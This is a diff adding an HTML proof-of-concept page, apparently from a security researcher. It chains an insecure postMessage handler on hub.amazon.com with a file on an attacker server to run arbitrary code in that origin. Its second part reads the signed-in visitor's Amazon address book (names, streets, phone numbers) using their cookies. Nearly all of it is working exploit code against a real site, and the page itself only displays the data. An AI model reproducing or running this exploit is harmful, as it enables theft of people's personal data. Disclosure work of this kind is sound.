@@ -1,0 +1,52 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>Another site</title>
+<p><button id="part1">Part 1: run a script on hub.amazon.com</button>
+<p><button id="part2">Part 2: show the address book of the account signed in here</button>
+
+<!-- Part 2 code. It shows the addresses on the page and sends nothing out. -->
+<script type="text/plain" id="code">
+(async()=>{
+const out=['xenoids security test. Script running on '+document.domain+'. It read this from the visitor\'s address book on www.amazon.com:',''];
+const text=e=>e?e.textContent.replace(/\s+/g,' ').trim():'';
+const r=await fetch('https://www.amazon.com/a/addresses',{credentials:'include'}).catch(()=>0);
+out.push('GET https://www.amazon.com/a/addresses  '+(r?'HTTP '+r.status:'not readable, signed out or sign-in too old'));
+if(r&&r.status==200){
+const d=new DOMParser().parseFromString(await r.text(),'text/html'),cards=[...d.querySelectorAll('[id^=ya-myab-display-address-block]')];
+out.push('   addresses in the book: '+cards.length);
+for(const c of cards){
+out.push('');
+for(const [k,i] of [['name','FullName'],['street','AddressLineOne'],['street 2','AddressLineTwo'],['city','CityStatePostalCode'],['country','Country'],['phone','PhoneNumber']]){
+const v=text(c.querySelector('#address-ui-widgets-'+i));
+if(v)out.push('   '+k.padEnd(9)+': '+v)}}}
+document.body.innerHTML='<pre id=pz style="font:15px/1.45 monospace;color:#111;background:#fff;padding:24px;margin:0;white-space:pre-wrap"></pre>';
+document.getElementById('pz').textContent=out.join('\n');
+setTimeout(()=>alert(document.domain),600)
+})()
+</script>
+
+<script>
+const VIEW = 'https://hub.amazon.com/counter/notifications/webagreements';
+const FILE = 'poc-1.polydactyl-animal.workers.dev/documents.json';     // on the attacker's server
+let timers = [];
+
+function run(code) {
+  timers.forEach(clearInterval);
+  // the file on that server runs the code in window.name, or alert(document.domain) when there is none
+  const w = window.open(VIEW, code ? `eval(decodeURIComponent("${encodeURIComponent(code)}"))//${Date.now()}` : '_blank');
+  const send = (id, responseData) => w.postMessage({id, type: 'RESPONSE', responseData}, '*');
+  let n = 0;
+  timers = [
+    setInterval(() => {
+      send('counterLoadAppInfo', {store: 'S1', storeInfo: {merchantId: 'M1', warehouseId: 'W1', storeFamily: 'F'},
+                                  countryCode: '/' + FILE + '?', domain: 'x'});
+      send('counterIhmLoginTokenRetriever', {accessToken: 't'});
+      send('counterIIBTokenRetriever', {openIdToken: 't'});
+    }, 300),
+    setInterval(() => { if (++n < 4) w.location = VIEW + '?r=' + n }, 25000),
+  ];
+}
+document.getElementById('part1').onclick = () => run();
+document.getElementById('part2').onclick = () => run(document.getElementById('code').textContent);
+</script>
